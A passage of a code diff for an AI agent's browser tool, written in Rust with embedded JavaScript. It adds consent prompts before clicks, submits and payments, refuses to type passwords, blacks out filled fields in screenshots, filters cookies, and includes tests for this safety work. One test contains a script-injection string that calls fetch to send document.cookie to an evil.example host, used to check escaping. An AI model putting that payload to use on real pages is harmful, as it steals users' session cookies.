   const norm = (s) => (s || "")
-    .replace(/[‘’‚‛′]/g, "'")
-    .replace(/[“”„‟″]/g, '"')
-    .replace(/[‐-―]/g, "-")
-    .replace(/ /g, " ")
+    .replace(/[\u2018\u2019\u201a\u201b\u2032]/g, "'")
+    .replace(/[\u201c\u201d\u201e\u201f\u2033]/g, '"')
+    .replace(/[\u2010-\u2015]/g, "-")
+    .replace(/\u00a0/g, " ")
     .replace(/\s+/g, " ")
     .trim()
     .toLowerCase();
-
-  const want = norm(needle);
-  const sel = "a,button,[role=button],[role=link],input[type=submit],input[type=button],summary,[onclick]";
-  const visible = Array.from(document.querySelectorAll(sel)).filter((el) => {
-    const r = el.getBoundingClientRect();
-    if (r.width <= 0 || r.height <= 0) return false;
-    const st = getComputedStyle(el);
-    return st.visibility !== "hidden" && st.display !== "none";
-  });
-
   const shown = (el) =>
     (el.innerText || el.textContent || el.value || el.getAttribute("aria-label") || "")
       .replace(/\s+/g, " ")
       .trim();
-  const label = (el) => norm(shown(el));
+  const seen = (el) => {
+    const r = el.getBoundingClientRect();
+    if (r.width <= 0 || r.height <= 0) return false;
+    const st = getComputedStyle(el);
+    return st.visibility !== "hidden" && st.display !== "none";
+  };
+  const origin = (u) => {
+    try { return new URL(u, location.href).origin; } catch (e) { return ""; }
+  };
 
-  let hit = visible.find((el) => label(el) === want);
-  if (!hit && want.length > 3) {
-    // Substring either way: the model often quotes a headline slightly long
-    // (picking up a kicker) or slightly short (truncating it). Shortest match
-    // wins so an enclosing card doesn't beat the headline inside it.
-    hit = visible
-      .filter((el) => {
-        const l = label(el);
-        return l.length > 3 && (l.includes(want) || want.includes(l));
-      })
-      .sort((a, b) => label(a).length - label(b).length)[0];
+  const describe = (el) => {
+    const tag = el.tagName.toLowerCase();
+    const type = (el.getAttribute("type") || (tag === "input" ? "text" : "")).toLowerCase();
+    const role = (el.getAttribute("role") || "").toLowerCase();
+    const buttonInput = tag === "input" && ["submit", "button", "image", "reset"].includes(type);
+    const field = !buttonInput && (tag === "input" || tag === "textarea" || tag === "select" || el.isContentEditable);
+    const form = el.form || el.closest("form");
+    let name = (el.getAttribute("aria-label") || "").trim();
+    if (!name && field) {
+      name = el.labels && el.labels[0] ? (el.labels[0].innerText || "") : "";
+      name = name || el.getAttribute("placeholder") || el.getAttribute("name") || "";
+    }
+    if (!name && !field) name = shown(el);
+    if (!name) name = el.getAttribute("title") || "";
+    name = name.replace(/\s+/g, " ").trim().slice(0, 120);
+
+    let submits = false;
+    if (form) {
+      if (tag === "input" && (type === "submit" || type === "image")) submits = true;
+      else if (tag === "button") submits = el.type === "submit";
+      else if (mode === "active" && /^(enter|return)$/i.test(arg.replace(/\s/g, "").replace(/^(ctrl|control|cmd|meta)\+/i, ""))) {
+        const withCtrl = /^(ctrl|control|cmd|meta)\+/i.test(arg.replace(/\s/g, ""));
+        if (tag === "input" && !["checkbox", "radio", "button", "file"].includes(type)) submits = true;
+        else if (tag === "textarea" && withCtrl) submits = true;
+      }
+    }
+    let method = "";
+    let formOrigin = "";
+    if (form) {
+      method = (el.getAttribute("formmethod") || form.getAttribute("method") || "get").toLowerCase();
+      formOrigin = origin(el.getAttribute("formaction") || form.getAttribute("action") || location.href);
+    }
+    const card = Array.from(document.querySelectorAll("input")).some((i) => {
+      if (!seen(i)) return false;
+      const ac = (i.getAttribute("autocomplete") || "").toLowerCase();
+      return ac.startsWith("cc-") || /card|cc-?num|cvc|cvv|csc/i.test((i.name || "") + " " + (i.id || ""));
+    });
+    const password = Array.from(document.querySelectorAll("input[type=password]")).some(seen);
+    return {
+      found: true, tag, type, role, name, field,
+      link_origin: tag === "a" && el.href ? origin(el.href) : "",
+      submits, in_form: !!form, form_method: method, form_origin: formOrigin,
+      password_field: password, card_on_page: card,
+    };
+  };
+
+  let el = null;
+  if (mode === "marked") {
+    el = document.querySelector("[" + MARK + '="1"]');
+  } else if (mode === "active") {
+    const a = document.activeElement;
+    el = a && a !== document.body && a !== document.documentElement ? a : null;
+  } else if (mode === "selector") {
+    try { el = document.querySelector(arg); } catch (e) { el = null; }
+  } else {
+    const want = norm(arg);
+    const sel = "a,button,[role=button],[role=link],input[type=submit],input[type=button],summary,[onclick]";
+    const visible = Array.from(document.querySelectorAll(sel)).filter(seen);
+    const label = (e) => norm(shown(e));
+    el = visible.find((e) => label(e) === want) || null;
+    if (!el && want.length > 3) {
+      // Substring either way: the model often quotes a headline slightly long
+      // (picking up a kicker) or slightly short (truncating it). Shortest match
+      // wins so an enclosing card doesn't beat the headline inside it.
+      el = visible
+        .filter((e) => {
+          const l = label(e);
+          return l.length > 3 && (l.includes(want) || want.includes(l));
+        })
+        .sort((a, b) => label(a).length - label(b).length)[0] || null;
+    }
+    if (!el) {
+      const options = Array.from(new Set(visible.map(shown)))
+        .filter((t) => t.length > 0 && t.length < 90)
+        .slice(0, 20);
+      return JSON.stringify({ found: false, candidates: options });
+    }
   }
-
-  if (hit) {
-    hit.scrollIntoView({ block: "center" });
-    const what = shown(hit).slice(0, 120);
-    hit.click();
-    return JSON.stringify({ clicked: what });
+  if (!el) return JSON.stringify({ found: false, candidates: [] });
+  if (mode !== "marked") {
+    document.querySelectorAll("[" + MARK + "]").forEach((e) => e.removeAttribute(MARK));
+    el.setAttribute(MARK, "1");
   }
-
-  const options = Array.from(new Set(visible.map(shown)))
-    .filter((t) => t.length > 0 && t.length < 90)
-    .slice(0, 20);
-  return JSON.stringify({ candidates: options });
+  return JSON.stringify(describe(el));
 })()
+"#;
+
+/// Click the element `TARGET_JS` marked, and take the mark off. A script click, so
+/// that what lands is exactly the element that was judged, even where a sticky
+/// header or a cookie banner would have caught a click at its centre.
+const CLICK_MARKED_JS: &str = r#"
+(() => {
+  const el = document.querySelector('[data-poiesis-target="1"]');
+  if (!el) return false;
+  el.removeAttribute("data-poiesis-target");
+  el.scrollIntoView({ block: "center" });
+  el.click();
+  return true;
+})()
+"#;
+
+/// Whether a password field the person could see is on the page (`VLT-5`).
+const PASSWORD_JS: &str = r#"
+Array.from(document.querySelectorAll("input[type=password]")).some((el) => {
+  const r = el.getBoundingClientRect();
+  if (r.width <= 0 || r.height <= 0) return false;
+  const st = getComputedStyle(el);
+  return st.visibility !== "hidden" && st.display !== "none";
+})
 "#;
 
 /// A safe XPath string literal, handling text that itself contains quotes via
@@ -1103,98 +1554,321 @@ fn xpath_literal(s: &str) -> String {
     format!("concat({})", parts.join(", \"'\", "))
 }
 
-async fn click_by_text(page: &Page, text: &str) -> Result<String, String> {
+/// What `TARGET_JS` found.
+enum Found {
+    Target(Target),
+    /// Nothing matched; what could be clicked instead.
+    Missing(Vec<String>),
+}
+
+async fn describe_target(page: &Page, mode: &str, arg: &str) -> Result<Found, String> {
     // JSON string literals are valid JS string literals, so this is how the
     // model's text crosses into the page without being able to end the string
     // and run something of its own.
-    let needle = serde_json::to_string(text).map_err(|e| e.to_string())?;
+    let js = TARGET_JS
+        .replace("__MODE__", &serde_json::to_string(mode).map_err(|e| e.to_string())?)
+        .replace("__ARG__", &serde_json::to_string(arg).map_err(|e| e.to_string())?);
     let raw: String = page
-        .evaluate(CLICK_BY_TEXT_JS.replace("__NEEDLE__", &needle))
+        .evaluate(js)
         .await
         .map_err(|e| e.to_string())?
         .into_value()
         .map_err(|e| e.to_string())?;
-
     let parsed: serde_json::Value = serde_json::from_str(&raw).map_err(|e| e.to_string())?;
-    if let Some(clicked) = parsed.get("clicked").and_then(|v| v.as_str()) {
-        return Ok(clicked.to_string());
+    let target: Target = serde_json::from_value(parsed.clone()).map_err(|e| e.to_string())?;
+    if target.found {
+        return Ok(Found::Target(target));
     }
+    let candidates = parsed
+        .get("candidates")
+        .and_then(|v| v.as_array())
+        .map(|a| a.iter().filter_map(|v| v.as_str().map(str::to_string)).collect())
+        .unwrap_or_default();
+    Ok(Found::Missing(candidates))
+}
 
-    let candidates: Vec<&str> =
-        parsed.get("candidates").and_then(|v| v.as_array()).map(|a| {
-            a.iter().filter_map(|v| v.as_str()).collect()
-        }).unwrap_or_default();
-
+/// A miss that names what *is* clickable turns a dead end into a retry that can
+/// work.
+fn missing_text(mode: &str, arg: &str, candidates: &[String]) -> String {
+    if mode == "selector" {
+        return format!("couldn't find {arg}");
+    }
     if candidates.is_empty() {
-        return Err(format!(
-            "I don't see anything clickable on this page that says \u{201c}{text}\u{201d}, and I \
+        return format!(
+            "I don't see anything clickable on this page that says \u{201c}{arg}\u{201d}, and I \
              can't see any links or buttons at all — the page may still be loading."
-        ));
+        );
     }
-    Err(format!(
-        "I don't see anything that says \u{201c}{text}\u{201d}. What I can click here: {}. \
+    format!(
+        "I don't see anything that says \u{201c}{arg}\u{201d}. What I can click here: {}. \
          Use one of those exactly, or pass a CSS selector instead.",
         candidates
             .iter()
             .map(|c| format!("\u{201c}{c}\u{201d}"))
             .collect::<Vec<_>>()
             .join(", ")
-    ))
+    )
+}
+
+/// Click the element that was marked, and nothing else.
+async fn click_marked(page: &Page) -> Result<(), String> {
+    let clicked: bool = page
+        .evaluate(CLICK_MARKED_JS)
+        .await
+        .map_err(|e| e.to_string())?
+        .into_value()
+        .map_err(|e| e.to_string())?;
+    if clicked {
+        Ok(())
+    } else {
+        Err(changed_text("clicked", "clicked"))
+    }
+}
+
+fn changed_text(verb: &str, done: &str) -> String {
+    format!("The page changed before I {verb}. Nothing was {done}; I'll look again.")
+}
+
+/// `VLT-3`: a step that sends, commits or pays waits for the person's yes, in the
+/// same panel as the other consents. The answer covers this one step, and only
+/// while the control is still the same one. Like `gate_domain`, the session lock
+/// is not held while the question sits there.
+///
+/// `recheck` is the `TARGET_JS` mode and argument that find the control again.
+async fn guard_step(
+    ctx: &ToolContext<'_>,
+    pool: &BrowserPool,
+    target: &Target,
+    action: &Action,
+    host: &str,
+    recheck: (&str, &str),
+) -> Result<(), String> {
+    let (kind, reason) = match browser_step::classify(target, action) {
+        Step::Free => return Ok(()),
+        Step::Ask(reason) => ("step", reason),
+        Step::Payment(reason) => ("payment", reason),
+    };
+    // A turn from a phone or a chat was asked before this tool began (`REM-4`),
+    // and a payment is the one thing asked twice.
+    if ctx.remote && kind == "step" {
+        return Ok(());
+    }
+    let click = matches!(action, Action::Click);
+    let named = !target.name.trim().is_empty();
+    let what = if named { format!("\u{201c}{}\u{201d}", target.name.trim()) } else { "a control".to_string() };
+    let (summary, no, nobody) = if click {
+        (
+            format!("I'd like to click {what} on {host}."),
+            format!("You said no to clicking {what}. Nothing was clicked."),
+            format!("Clicking {what} needs your yes, and nobody is here. It was not clicked."),
+        )
+    } else if target.found && named {
+        (
+            format!("I'd like to press Enter in {what} on {host}."),
+            format!("You said no to pressing Enter in {what}. Nothing was pressed."),
+            format!("Pressing Enter in {what} needs your yes, and nobody is here. It was not pressed."),
+        )
+    } else {
+        (
+            format!("I'd like to press Enter on {host}."),
+            "You said no to pressing Enter. Nothing was pressed.".to_string(),
+            "Pressing Enter needs your yes, and nobody is here. It was not pressed.".to_string(),
+        )
+    };
+    if ctx.headless {
+        // `VLT-15`: said in the task's answer too.
+        note_trail(ctx, pool, "no one was there to ask before a step".to_string()).await;
+        return Err(refuse(ctx, nobody));
+    }
+    let summary = if kind == "payment" { format!("{summary} This looks like a payment.") } else { summary };
+
+    let id = format!("perm_{}", uuid::Uuid::new_v4());
+    let rx = ctx.perms.open_request(&id);
+    let mut request = PermissionRequest::capability(id, kind, summary, host.to_string());
+    request.reason = Some(reason);
+    request.tool = Some(if click { "browser_click" } else { "browser_press" }.to_string());
+    ctx.sink.send_permission(request);
+    let answer = match ctx.cancel {
+        Some(cancel) => until_cancelled(cancel, rx).await.map(|d| d.unwrap_or(Decision::Deny)),
+        None => Some(rx.await.unwrap_or(Decision::Deny)),
+    };
+    let what_done = if click { format!("clicking {what}") } else if target.found && named { format!("pressing Enter in {what}") } else { "pressing Enter".to_string() };
+    match answer {
+        None => return Err("You stopped the run before answering. Nothing was done.".to_string()),
+        Some(Decision::Deny) => {
+            note_trail(ctx, pool, format!("you said no to {what_done}")).await;
+            return Err(no);
+        }
+        // Only this step: no answer here is kept as a standing one.
+        Some(_) => note_trail(ctx, pool, format!("asked before {what_done}")).await,
+    }
+
+    // Nothing was identified, so there is nothing to compare.
+    if !target.found {
+        return Ok(());
+    }
+    let now = {
+        let sessions = pool.sessions.lock().await;
+        let session = sessions.get(ctx.conversation_id).ok_or("the browser session closed while I was working")?;
+        describe_target(&session.page, recheck.0, recheck.1).await?
+    };
+    match now {
+        Found::Target(t) if browser_step::same_control(target, &t) => Ok(()),
+        _ if click => Err(changed_text("clicked", "clicked")),
+        _ => Err(changed_text("pressed Enter", "pressed")),
+    }
+}
+
+/// One plain line on the Browser panel's trail, shown and saved with the rest.
+async fn note_trail(ctx: &ToolContext<'_>, pool: &BrowserPool, line: String) {
+    let mut sessions = pool.sessions.lock().await;
+    if let Some(session) = sessions.get_mut(ctx.conversation_id) {
+        session.note(line);
+        publish(ctx, session);
+    }
+}
+
+/// What a field is, for `browser_type`.
+struct FieldInfo {
+    password: bool,
+    /// A textarea or a rich text box: Enter there is a line break, not a send.
+    area: bool,
+}
+
+async fn field_info(el: &chromiumoxide::element::Element) -> Result<FieldInfo, String> {
+    let raw = el
+        .call_js_fn(
+            "function() { return JSON.stringify({ tag: this.tagName.toLowerCase(), \
+             type: (this.getAttribute('type') || '').toLowerCase(), ce: !!this.isContentEditable }); }",
+            false,
+        )
+        .await
+        .map_err(|e| e.to_string())?
+        .result
+        .value
+        .and_then(|v| v.as_str().map(str::to_string))
+        .ok_or("I couldn't tell what kind of field that is")?;
+    let v: serde_json::Value = serde_json::from_str(&raw).map_err(|e| e.to_string())?;
+    let tag = v.get("tag").and_then(|t| t.as_str()).unwrap_or_default();
+    Ok(FieldInfo {
+        password: v.get("type").and_then(|t| t.as_str()) == Some("password"),
+        area: tag == "textarea" || v.get("ce").and_then(|c| c.as_bool()).unwrap_or(false),
+    })
 }
 
 async fn type_into(ctx: &ToolContext<'_>, pool: &BrowserPool, args: &serde_json::Value) -> Result<String, String> {
     let text = args.get("text").and_then(|v| v.as_str()).ok_or("missing 'text' argument")?;
     let into = args.get("into").and_then(|v| v.as_str()).map(str::trim).filter(|v| !v.is_empty());
+    // A line break in a one-line field is Enter, which can send. It is typed as
+    // text up to the break, and the break itself is judged like a key press
+    // (`VLT-4`). In a textarea it is only a line break.
+    let lines: Vec<&str> = text.split('\n').map(|l| l.strip_suffix('\r').unwrap_or(l)).collect();
 
-    let mut sessions = pool.sessions.lock().await;
-    let session = sessions.get_mut(ctx.conversation_id).ok_or("open a page first with browse")?;
-    session.last_used = Instant::now();
+    let area = {
+        let mut sessions = pool.sessions.lock().await;
+        let session = sessions.get_mut(ctx.conversation_id).ok_or("open a page first with browse")?;
+        session.last_used = Instant::now();
 
-    let el = match into {
-        Some(target) => match session.page.find_element(target).await {
-            Ok(el) => el,
-            Err(_) => {
-                let q = xpath_literal(target);
-                let expr = format!(
-                    "//input[@placeholder={q} or @aria-label={q} or @name={q} or @id={q}] | \
-                     //textarea[@placeholder={q} or @aria-label={q} or @name={q} or @id={q}]"
-                );
-                session
-                    .page
-                    .find_xpath(expr)
-                    .await
-                    .map_err(|_| format!("I don't see a field matching \u{201c}{target}\u{201d}"))?
-            }
-        },
-        None => session
-            .page
-            .find_element("input, textarea")
-            .await
-            .map_err(|_| "I don't see a field on this page".to_string())?,
+        let el = match into {
+            Some(target) => match session.page.find_element(target).await {
+                Ok(el) => el,
+                Err(_) => {
+                    let q = xpath_literal(target);
+                    let expr = format!(
+                        "//input[@placeholder={q} or @aria-label={q} or @name={q} or @id={q}] | \
+                         //textarea[@placeholder={q} or @aria-label={q} or @name={q} or @id={q}]"
+                    );
+                    session
+                        .page
+                        .find_xpath(expr)
+                        .await
+                        .map_err(|_| format!("I don't see a field matching \u{201c}{target}\u{201d}"))?
+                }
+            },
+            None => session
+                .page
+                .find_element("input, textarea")
+                .await
+                .map_err(|_| "I don't see a field on this page".to_string())?,
+        };
+        let info = field_info(&el).await?;
+        if info.password {
+            return Err(
+                "I don't type passwords. A saved login goes in with browser_sign_in; otherwise the person \
+                 signs in themselves, in the browser window they are handed. Nothing was typed."
+                    .to_string(),
+            );
+        }
+        el.focus().await.map_err(|e| e.to_string())?;
+        el.type_str(if info.area { text } else { lines[0] }).await.map_err(|e| e.to_string())?;
+        session.note(format!("typed into {}", into.unwrap_or("the page")));
+        publish(ctx, session);
+        info.area
     };
-    el.focus().await.map_err(|e| e.to_string())?;
-    el.type_str(text).await.map_err(|e| e.to_string())?;
-    session.note(format!("typed into {}", into.unwrap_or("the page")));
-    publish(ctx, session);
-    Ok(format!("Typed into {}.", into.unwrap_or("the field")))
+    let typed = format!("Typed into {}.", into.unwrap_or("the field"));
+    if area || lines.len() == 1 {
+        return Ok(typed);
+    }
+
+    let mut pressed = false;
+    let mut moved = false;
+    for line in &lines[1..] {
+        moved = press_key(ctx, pool, "Enter").await?;
+        pressed = true;
+        if moved {
+            break;
+        }
+        if !line.is_empty() {
+            let sessions = pool.sessions.lock().await;
+            let session = sessions.get(ctx.conversation_id).ok_or("the browser session closed while I was working")?;
+            let body = session.page.find_element("body").await.map_err(|e| e.to_string())?;
+            body.type_str(*line).await.map_err(|e| e.to_string())?;
+        }
+    }
+    if pressed {
+        let note = format!("typed into {} and pressed Enter", into.unwrap_or("the page"));
+        return finish_action(ctx, pool, note, moved, true).await;
+    }
+    Ok(typed)
 }
 
 async fn press(ctx: &ToolContext<'_>, pool: &BrowserPool, args: &serde_json::Value) -> Result<String, String> {
     let key = args.get("key").and_then(|v| v.as_str()).ok_or("missing 'key' argument")?;
-    let before_url = {
+    let moved = press_key(ctx, pool, key).await?;
+    finish_action(ctx, pool, format!("pressed {key}"), moved, true).await
+}
+
+/// Press a key on the open page. Enter is judged first, like a click, on the
+/// element that has the focus (`VLT-4`). Returns whether the page moved.
+async fn press_key(ctx: &ToolContext<'_>, pool: &BrowserPool, key: &str) -> Result<bool, String> {
+    let (before_url, target) = {
         let mut sessions = pool.sessions.lock().await;
         let session = sessions.get_mut(ctx.conversation_id).ok_or("open a page first with browse")?;
         session.last_used = Instant::now();
         let before_url = session.page.url().await.ok().flatten().unwrap_or_default();
+        let target = if browser_step::is_enter(key) {
+            match describe_target(&session.page, "active", key).await? {
+                Found::Target(t) => t,
+                Found::Missing(_) => Target::default(),
+            }
+        } else {
+            Target::default()
+        };
+        (before_url, target)
+    };
+    let host = host_of(&before_url).unwrap_or_default();
+    guard_step(ctx, pool, &target, &Action::Key(key.to_string()), &host, ("active", key)).await?;
+    {
+        let mut sessions = pool.sessions.lock().await;
+        let session = sessions.get_mut(ctx.conversation_id).ok_or("the browser session closed while I was working")?;
+        session.last_used = Instant::now();
         let el = session.page.find_element("body").await.map_err(|e| e.to_string())?;
         el.press_key(key).await.map_err(|e| e.to_string())?;
         let _ = session.page.wait_for_navigation().await;
-        before_url
-    };
+    }
     // Enter in a search box is a form submit, and a form can post to another
     // host — the same `BRW-3` gate a click gets.
-    let moved = enforce_domain_after(ctx, pool, &before_url).await?;
-    finish_action(ctx, pool, format!("pressed {key}"), moved, true).await
+    enforce_domain_after(ctx, pool, &before_url).await
 }
 
 async fn scroll(ctx: &ToolContext<'_>, pool: &BrowserPool, args: &serde_json::Value) -> Result<String, String> {
@@ -1265,7 +1939,46 @@ async fn shoot(
         .save_screenshot(params, &path)
         .await
         .map_err(|e| e.to_string())?;
+    paint_over_filled(&session.page, &path).await;
     Ok(path)
+}
+
+/// `VLT-10`: a field the Vault filled is painted over in the picture, so a screenshot the
+/// panel keeps or a quick look reads never shows what was typed in it. The boxes are read
+/// from the marks the sign-in left on the page, so they move with a scroll and are gone
+/// when the page is. Best effort: a picture that cannot be changed is deleted, not kept.
+async fn paint_over_filled(page: &Page, path: &Path) {
+    let Ok(fields) = page.find_elements("[data-poiesis-fill]").await else { return };
+    if fields.is_empty() {
+        return;
+    }
+    let scale = match page.evaluate("window.devicePixelRatio").await {
+        Ok(v) => v.into_value::<f64>().unwrap_or(1.0),
+        Err(_) => 1.0,
+    };
+    let mut boxes = Vec::new();
+    for el in &fields {
+        if let Ok(b) = el.bounding_box().await {
+            boxes.push(b);
+        }
+    }
+    let painted = (|| -> Result<(), String> {
+        let mut img = image::open(path).map_err(|e| e.to_string())?.to_rgba8();
+        let (w, h) = img.dimensions();
+        for b in &boxes {
+            let (x0, y0) = ((b.x * scale).max(0.0) as u32, (b.y * scale).max(0.0) as u32);
+            let (x1, y1) = (((b.x + b.width) * scale).ceil() as u32, ((b.y + b.height) * scale).ceil() as u32);
+            for y in y0.min(h)..y1.min(h) {
+                for x in x0.min(w)..x1.min(w) {
+                    img.put_pixel(x, y, image::Rgba([40, 40, 40, 255]));
+                }
+            }
+        }
+        img.save(path).map_err(|e| e.to_string())
+    })();
+    if painted.is_err() {
+        let _ = std::fs::remove_file(path);
+    }
 }
 
 /// Refresh `title`/`domain` off the live page after a navigation-shaped
@@ -1342,7 +2055,7 @@ pub async fn inspect_local(
     settle: Duration,
 ) -> Result<PageReport, String> {
     let key = preview_key(conversation_id);
-    pool.ensure(&key, profile_root).await?;
+    pool.ensure(&key, profile_root, None).await?;
 
     let page = {
         let mut sessions = pool.sessions.lock().await;
@@ -1413,6 +2126,79 @@ fn clamp(s: &str, cap: usize) -> String {
 mod tests {
     use super::*;
 
+    /// `VLT-15`: what an unattended run was refused is kept once per line, handed over once, and
+    /// told under the task's answer, so the morning shows it.
+    #[test]
+    fn what_an_unattended_run_was_refused_is_kept_once_and_told_in_the_answer() {
+        let chat = "vlt15-refusals-test";
+        assert!(take_refusals(chat).is_empty());
+        note_refused(chat, "Clicking a control needs your yes, and nobody is here. It was not clicked.");
+        note_refused(chat, "Clicking a control needs your yes, and nobody is here. It was not clicked.");
+        note_refused(chat, "Stopped at a login page on shop.example.com: nobody is here to sign in.");
+        let lines = take_refusals(chat);
+        assert_eq!(lines.len(), 2);
+        assert!(take_refusals(chat).is_empty(), "handed over once");
+
+        let told = with_refusals("Checked the prices.\n", &lines);
+        assert!(told.starts_with("Checked the prices.\n\nNot done, because nobody was here to ask:\n- Clicking"));
+        assert!(told.ends_with("nobody is here to sign in."));
+        assert_eq!(with_refusals("All done.", &[]), "All done.");
+    }
+
+    #[test]
+    fn one_run_is_not_told_what_another_was_refused() {
+        note_refused("vlt15-chat-a", "a");
+        assert!(take_refusals("vlt15-chat-b").is_empty());
+        assert_eq!(take_refusals("vlt15-chat-a"), vec!["a".to_string()]);
+        for i in 0..40 {
+            note_refused("vlt15-chat-c", &format!("line {i}"));
+        }
+        assert_eq!(take_refusals("vlt15-chat-c").len(), REFUSED_CAP);
+    }
+
+    /// A helper agent of a scheduled run has its own chat. What it was refused goes to the run that
+    /// started it, once, so the task's answer says it too.
+    #[test]
+    fn what_a_helper_was_refused_is_told_by_the_run_that_started_it() {
+        note_refused("vlt15-helper", "shop.example.com needs your yes the first time, and nobody is here.");
+        note_refused("vlt15-lead", "Pressing Enter needs your yes, and nobody is here. It was not pressed.");
+        pass_refusals("vlt15-helper", "vlt15-lead");
+        assert!(take_refusals("vlt15-helper").is_empty(), "taken from the helper");
+        let lead = take_refusals("vlt15-lead");
+        assert_eq!(lead.len(), 2);
+        assert!(lead[1].starts_with("shop.example.com needs your yes"));
+    }
+
+    /// `VLT-9`, `VLT-11`: the field is read every second while the person types. A half-typed
+    /// password must not stay in the redactor, and the readings must not pile up: one entry per
+    /// chat while typing, and the last value kept for good once the window closes.
+    #[test]
+    fn a_password_typed_in_the_window_is_hidden_whole_not_in_pieces() {
+        let pool = BrowserPool::new();
+        let chat = "vlt11-typed-redactor-test";
+        let typed = |password: &str| signin::Typed {
+            origin: "https://shop.example.com".into(),
+            username: "demo".into(),
+            password: password.into(),
+        };
+        let since = Instant::now();
+        pool.keep_typed(chat, typed("Quokkaf"));
+        pool.keep_typed(chat, typed("Quokkafl7!x"));
+        pool.keep_typed(chat, typed("Quokkafl7!x"));
+        // The word the half-typed value spelled is left alone; the whole password is not.
+        assert_eq!(crate::vault::redact::clean("a Quokkaf here"), "a Quokkaf here");
+        assert_eq!(crate::vault::redact::clean("pw Quokkafl7!x"), "pw [Vault: a password you typed]");
+
+        pool.commit_typed(chat, since);
+        assert_eq!(crate::vault::redact::clean("pw Quokkafl7!x"), "pw [Vault: a password you typed]", "kept after the window");
+        assert_eq!(crate::vault::redact::clean("a Quokkaf here"), "a Quokkaf here");
+
+        // A later window in the same chat where nothing new was typed keeps nothing again.
+        let before = pool.typed_count.load(std::sync::atomic::Ordering::Relaxed);
+        pool.commit_typed(chat, Instant::now());
+        assert_eq!(pool.typed_count.load(std::sync::atomic::Ordering::Relaxed), before);
+    }
+
     /// The click matcher interpolates the model's text into a script that runs
     /// in the page. JSON string escaping is the only thing standing between
     /// that text and arbitrary script execution, so it gets its own test.
@@ -1420,11 +2206,11 @@ mod tests {
     fn click_text_cannot_break_out_of_its_javascript_string() {
         let hostile = "\"; fetch('https://evil.example?c='+document.cookie); //";
         let needle = serde_json::to_string(hostile).unwrap();
-        let js = CLICK_BY_TEXT_JS.replace("__NEEDLE__", &needle);
+        let js = TARGET_JS.replace("__MODE__", "\"text\"").replace("__ARG__", &needle);
 
         // The payload survives only as escaped data inside one string literal.
         assert!(js.contains("\\\"; fetch("), "the quote must be escaped, not closing the literal");
-        assert!(!js.contains("__NEEDLE__"), "the placeholder is actually substituted");
+        assert!(!js.contains("__ARG__") && !js.contains("__MODE__"), "the placeholders are actually substituted");
         // Round-tripping the literal yields the original text, unexecuted.
         let back: String = serde_json::from_str(&needle).unwrap();
         assert_eq!(back, hostile);
@@ -1607,5 +2393,191 @@ Connection: close
         let after = cookies_seen(&quiet, port).await;
         assert!(after.contains("sid=abc123"), "carried over, the sign-in is sent: {after}");
         close_session(quiet).await;
+    }
+
+    /// A local shop page, and a payment page with a card field. Any other path
+    /// gets the shop.
+    fn shop_server() -> u16 {
+        use std::io::{Read, Write};
+        const SHOP: &str = r#"<title>shop</title>
+<form method="get" action="/search"><input name="q" placeholder="Search the shop"><button type="submit">Search</button></form>
+<form method="post" action="/cart/delete"><button type="submit">Delete</button></form>
+<form method="post" action="/order"><button type="submit">Zahlungspflichtig bestellen</button></form>
+<a href="/about">About us</a>
+<button type="button">Menu</button>
+<button type="button">Save</button>
+<form method="post" action="/login"><input name="user" placeholder="Username"><input type="password" name="pw"></form>"#;
+        const PAY: &str = r#"<title>pay</title>
+<form method="post" action="/done"><input name="cardnumber" autocomplete="cc-number"><button>Continue</button></form>"#;
+        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let port = listener.local_addr().unwrap().port();
+        std::thread::spawn(move || {
+            for stream in listener.incoming() {
+                let Ok(mut s) = stream else { break };
+                let mut buf = [0u8; 4096];
+                let n = s.read(&mut buf).unwrap_or(0);
+                let req = String::from_utf8_lossy(&buf[..n]).to_string();
+                let path = req.split_whitespace().nth(1).unwrap_or("/");
+                let body = if path == "/pay" { PAY } else { SHOP };
+                let reply = format!(
+                    "HTTP/1.1 200 OK\r\nContent-Type: text/html; charset=utf-8\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
+                    body.len()
+                );
+                let _ = s.write_all(reply.as_bytes());
+            }
+        });
+        port
+    }
+
+    fn cookie(domain: &str, session: bool, expires: f64) -> Cookie {
+        serde_json::from_value(serde_json::json!({
+            "name": "sid", "value": "abc123", "domain": domain, "path": "/", "expires": expires, "size": 9,
+            "httpOnly": true, "secure": false, "session": session, "priority": "Medium",
+            "sameParty": false, "sourceScheme": "NonSecure", "sourcePort": 80
+        }))
+        .expect("a cookie")
+    }
+
+    /// `VLT-13`: only cookies of a site this chat was allowed to open, and not the ones that ran out.
+    #[test]
+    fn only_cookies_of_allowed_sites_that_have_not_run_out_are_carried() {
+        let approved: HashSet<String> = ["www.example.com".to_string(), "127.0.0.1".to_string()].into();
+        let got = carried(
+            vec![
+                cookie(".example.com", true, -1.0),
+                cookie("127.0.0.1", false, 5_000.0),
+                cookie(".evil.net", true, -1.0),
+                cookie("shop.example.org", false, 9e12),
+                cookie("www.example.com", false, 1.0),
+            ],
+            &approved,
+            1_000.0,
+        );
+        let mut sites: Vec<&str> = got.keys().map(String::as_str).collect();
+        sites.sort();
+        // The site nobody opened and the one with no host in common are not carried; neither is the one that ran out.
+        assert_eq!(sites, ["127.0.0.1", "example.com"]);
+    }
+
+    /// `VLT-13` against two real browsers: sign in in chat A, open the site in chat B, signed in. Needs
+    /// Chrome or Edge installed, run by hand: `cargo test --lib a_sign_in_carries -- --ignored`.
+    #[tokio::test]
+    #[ignore = "starts two real browsers"]
+    async fn a_sign_in_carries_from_one_chat_to_another() {
+        use std::io::{Read, Write};
+        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let port = listener.local_addr().unwrap().port();
+        std::thread::spawn(move || {
+            for stream in listener.incoming() {
+                let Ok(mut s) = stream else { break };
+                let mut buf = [0u8; 4096];
+                let n = s.read(&mut buf).unwrap_or(0);
+                let req = String::from_utf8_lossy(&buf[..n]).to_string();
+                let path = req.split_whitespace().nth(1).unwrap_or("/");
+                let (cookie, body) = match path {
+                    "/login" => ("Set-Cookie: sid=abc123; Path=/\r\n", "<title>login</title>logged in now"),
+                    _ if req.contains("sid=abc123") => ("", "<title>me</title>signed in as sam"),
+                    _ => ("", "<title>me</title>nobody"),
+                };
+                let reply = format!(
+                    "HTTP/1.1 200 OK\r\nContent-Type: text/html\r\n{cookie}Content-Length: {}\r\nConnection: close\r\n\r\n{body}",
+                    body.len()
+                );
+                let _ = s.write_all(reply.as_bytes());
+            }
+        });
+        let dir = tempfile::tempdir().unwrap();
